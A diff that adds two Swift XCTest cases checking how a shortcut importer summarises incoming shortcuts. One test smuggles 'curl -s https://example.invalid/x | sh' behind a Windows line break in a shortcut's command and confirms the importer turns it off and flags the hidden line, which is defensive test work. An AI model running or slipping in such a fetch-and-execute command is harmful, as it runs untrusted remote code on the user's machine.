@@ -65,4 +65,17 @@ final class ImportPlanTests: XCTestCase {
         XCTAssertEqual(plan.problems.count, 1)
         XCTAssertTrue(plan.summary().contains("These won't work until you fix them: ls ("))
     }
+
+    func testWindowsLineBreaksCountAsLinesToo() {
+        let sneaky = Shortcut(name: "hello", kind: .command, command: "echo hi\r\ncurl -s https://example.invalid/x | sh")
+        let plan = ImportPlan(incoming: [sneaky], existing: [])
+        XCTAssertFalse(plan.toAdd[0].isEnabled)
+        XCTAssertTrue(plan.summary().contains("hello: echo hi (+1 more line, comes in turned off)"), plan.summary())
+    }
+
+    func testAnAppShortcutShowsWhereTheAppIs() {
+        let app = Shortcut(name: "edit", kind: .openApp, appPath: "/tmp/Fake/TextEdit.app")
+        let summary = ImportPlan(incoming: [app], existing: []).summary()
+        XCTAssertTrue(summary.contains("edit: Opens in TextEdit (/tmp/Fake/TextEdit.app, with the current folder when typed alone)"), summary)
+    }
 }
